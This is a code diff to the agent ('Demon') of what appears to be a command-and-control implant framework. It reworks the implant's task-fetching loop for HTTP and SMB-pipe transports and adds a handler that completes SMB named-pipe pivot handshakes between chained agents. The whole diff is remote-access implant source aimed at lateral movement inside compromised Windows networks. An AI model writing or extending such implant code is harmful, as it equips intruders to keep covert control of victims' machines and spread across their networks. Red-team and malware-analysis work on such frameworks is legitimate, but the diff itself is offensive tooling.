@@ -111,25 +111,19 @@ VOID CommandDispatcher( VOID )
             continue;
         }
 
+        /* Native v3：HTTP 与 SMB 管道均由 PackageTransmitAll 同步取回响应任务。 */
+        if ( ! PackageTransmitAll( &DataBuffer, &DataBufferSize ) )
+        {
 #ifdef TRANSPORT_HTTP
-        /* Send our buffer. */
-        if ( ! PackageTransmitAll( &DataBuffer, &DataBufferSize ) && ! HostCheckup() )
-        {
-            CommandExit( NULL );
-        }
-
-/* SMB */
+            if ( ! HostCheckup() )
+            {
+                CommandExit( NULL );
+            }
 #else
-        // send all the packages we might have
-        PackageTransmitAll( NULL, NULL );
-
-        // read from pipe to receive new tasks
-        if ( ! SMBGetJob( &DataBuffer, &DataBufferSize ) )
-        {
-            PUTS( "SMBGetJob failed" )
-            continue;
-        }
+            PUTS( "PackageTransmitAll failed" )
+            break;
 #endif
+        }
 
         if ( DataBuffer && DataBufferSize > 0 ) {
             ParserNew( &Parser, DataBuffer, DataBufferSize );
@@ -2665,6 +2659,36 @@ VOID CommandPivot( PPARSER Parser )
             PackageAddInt32( Package, AgentID );
 
             break;
+        }
+
+        case DEMON_PIVOT_SMB_CONNECT_ACK:
+        {
+            PUTS( "DEMON_PIVOT_SMB_CONNECT_ACK" )
+
+            DWORD    TempId   = ParserGetInt32( Parser );
+            UINT32   DataSize = 0;
+            PBYTE    Data     = ParserGetBytes( Parser, &DataSize );
+            PPIVOT_DATA PivotData = PivotGet( TempId );
+
+            if ( PivotData && Data && DataSize >= sizeof( UINT32 ) )
+            {
+                UINT32 ChildId = 0;
+                BUFFER Out     = { 0 };
+
+                MemCopy( &ChildId, Data, sizeof( UINT32 ) );
+                PivotData->DemonID = ChildId;
+                Out.Buffer = Data;
+                Out.Length = DataSize;
+
+                if ( ! PipeWrite( PivotData->Handle, &Out ) )
+                    PACKAGE_ERROR_WIN32
+                else
+                    PRINTF( "Pivot handshake ack written to agent %x\n", ChildId )
+            }
+            else
+                PRINTF( "Pivot handshake ack target %x not found\n", TempId )
+
+            return;
         }
 
         case DEMON_PIVOT_SMB_COMMAND:
